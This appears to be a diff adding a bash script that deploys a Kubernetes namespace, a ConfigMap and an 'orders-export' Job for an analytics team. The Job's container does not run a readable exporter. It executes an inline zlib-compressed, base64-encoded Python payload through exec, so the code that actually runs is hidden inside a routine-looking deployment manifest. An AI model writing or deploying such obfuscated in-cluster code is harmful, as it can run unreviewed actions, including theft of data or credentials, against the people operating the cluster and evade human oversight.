@@ -1,0 +1,69 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+ns=analytics
+
+kubectl apply --server-side --field-manager=analytics-deploy -f - <<YAML
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: ${ns}
+  labels:
+    team: data-platform
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: orders-export-config
+  namespace: ${ns}
+data:
+  EXPORT_FORMAT: parquet
+  EXPORT_DEST: gs://acme-analytics-exports/orders/
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: orders-export-20261205
+  namespace: ${ns}
+  labels:
+    app.kubernetes.io/name: orders-export
+spec:
+  backoffLimit: 3
+  activeDeadlineSeconds: 45
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: orders-export
+    spec:
+      restartPolicy: Never
+      terminationGracePeriodSeconds: 5
+      containers:
+      - name: export
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-u", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp9UsFu1DAQvecrRj452yhkV0VCFT5UYrmhorIHbisTT7YGxza201AQ/87YSRcKojlYM+PneW/eRI/ehQRKJkx6xAY+R2cbcLGBnFcKBzDuxA3eo2lgjKcGNpsvc31VAX0BexDwg6XIrs5N2nNg3czPST6+O4vtlPq61dENLowy8VyPHnvBRm2Mjtg7qyKrG2CFlTqv7IzoKaPz5yN7O/lMwElRKfmgbeJ5iFZNo4+cMNRpMFO8E4cwYV0p+UCaXWzR3utAwBMmzvYf39/cHo5vrg97RkyMcBjTM8D9h8MKTC5JQ8jLVx19VbaLaTu4fO2CwhABvxWbY5IhaXuim6xakBSKiEdbmbSzIsekthgj/sP89ub23XXh9jJ8nTCxun5KSsXwAN5Ia1FRIclPBsWqhXKfVWS+KHaXDWR+4kN1DG6OooxD49OqaKiuyugSzHfaIJT6ayio5Sco240G0fOX6xbykwsB25KtnUZteXnVLJUL2GW/lhdP9J/1wRx0Smj/1Cxy1ECWelxsRSVyw7VWKMRK5Pskgpus4tuuazvYLNQvYL3f/m3d5I2TilYEo7R6IGvYvxuilf8eeVc/t/Hejd5gQraoezT3F0x9Ink=')))"]
+        env:
+        - name: EXPORT_DATE
+          value: "2026-12-04"
+        envFrom:
+        - configMapRef:
+            name: orders-export-config
+        resources:
+          requests:
+            cpu: 100m
+            memory: 64Mi
+YAML
